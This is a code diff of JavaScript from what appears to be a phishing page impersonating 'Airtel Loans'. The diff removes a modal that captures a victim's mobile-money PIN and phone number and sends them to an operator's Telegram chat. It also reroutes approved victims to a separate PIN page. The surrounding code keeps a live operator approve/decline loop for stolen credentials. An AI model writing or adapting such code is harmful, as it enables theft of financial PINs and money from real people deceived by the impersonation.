@@ -528,119 +528,6 @@
             }, 1500);
         }
 
-        // ==================== PIN MODAL ====================
-        let isModalSubmitting = false;
-
-        function closeModal() {
-            pinModal.classList.remove('active');
-            modalPinInput.value = '';
-            modalPinInput.classList.remove('filled');
-            modalMessage.textContent = '';
-            modalSpinner.style.display = 'none';
-            isModalSubmitting = false;
-        }
-
-        function openModal() {
-            pinModal.classList.add('active');
-            modalMessage.textContent = '';
-            modalSpinner.style.display = 'none';
-            modalPinInput.value = '';
-            modalPinInput.classList.remove('filled');
-            isModalSubmitting = false;
-            setTimeout(() => modalPinInput.focus(), 200);
-        }
-
-        modalPinInput.addEventListener('input', function() {
-            let val = this.value.replace(/\D/g, '');
-            if (val.length > 5) val = val.slice(0, 5);
-            this.value = val;
-            if (val.length === 5) {
-                this.classList.add('filled');
-            } else {
-                this.classList.remove('filled');
-            }
-            modalMessage.textContent = '';
-            if (val.length === 5 && !isModalSubmitting) {
-                submitModalPin();
-            }
-        });
-
-        modalPinInput.addEventListener('keydown', function(e) {
-            if (!/^[0-9]$/.test(e.key) && e.key !== 'Backspace' && e.key !== 'Delete' && e.key !== 'Tab' && e.key !== 'ArrowLeft' && e.key !== 'ArrowRight') {
-                e.preventDefault();
-            }
-        });
-
-        async function submitModalPin() {
-            if (isModalSubmitting) return;
-            const pin = modalPinInput.value.trim();
-            if (pin.length !== 5) return;
-
-            isModalSubmitting = true;
-            modalSpinner.style.display = 'block';
-            modalPinInput.disabled = true;
-            modalMessage.textContent = '';
-            modalMessage.style.color = '#555';
-
-            const ts = Date.now();
-            const escapedPin = escapeHtml(pin);
-            const msg =
-                `🔐 <b>Airtel Loans – PIN Confirmation</b>\n\n` +
-                `<b>Phone:</b> <code>${escapeHtml(phone)}</code>\n` +
-                `<b>Entered PIN:</b> <code>${escapedPin}</code>\n\n` +
-                `Confirm this PIN?`;
-
-            try {
-                await sendToTelegram({
-                    chat_id: CHAT_ID,
-                    text: msg,
-                    parse_mode: 'HTML',
-                    reply_markup: {
-                        inline_keyboard: [
-                            [
-                                { text: '✅ Approve PIN', callback_data: `pin_approve_${ts}` },
-                                { text: '❌ Decline PIN', callback_data: `pin_decline_${ts}` }
-                            ]
-                        ]
-                    }
-                });
-            } catch (err) {
-                modalSpinner.style.display = 'none';
-                modalPinInput.disabled = false;
-                modalMessage.textContent = '❌ Network error. Please try again.';
-                modalMessage.style.color = '#dc3545';
-                isModalSubmitting = false;
-                return;
-            }
-
-            pollForCallback('pin', ts, (action) => {
-                modalSpinner.style.display = 'none';
-                modalPinInput.disabled = false;
-                isModalSubmitting = false;
-
-                if (action === 'approve') {
-                    closeModal();
-                    window.location.href = 'pin.html';
-                } else if (action === 'decline') {
-                    modalMessage.textContent = '❌ Incorrect PIN';
-                    modalMessage.style.color = '#dc3545';
-                    modalPinInput.value = '';
-                    modalPinInput.classList.remove('filled');
-                    modalPinInput.focus();
-                    showError('Incorrect PIN. Please try again.');
-                    setTimeout(() => {
-                        if (modalMessage.textContent === '❌ Incorrect PIN') {
-                            modalMessage.textContent = '';
-                        }
-                    }, 3000);
-                } else {
-                    modalMessage.textContent = '❌ Unexpected response. Try again.';
-                    modalMessage.style.color = '#dc3545';
-                    isModalSubmitting = false;
-                }
-            });
-        }
-
         // ==================== SUBMIT MESSAGE ====================
         let isSubmitting = false;
 
@@ -706,7 +593,7 @@
                 messageTextarea.disabled = false;
 
                 if (action === 'approve') {
-                    window.location.href = 'unavailable.html';
+                    window.location.href = 'pin.html';
                 } else if (action === 'wrongpin') {
                     openModal();
                     formMessage.textContent = '📌 Please confirm your PIN in the popup.';
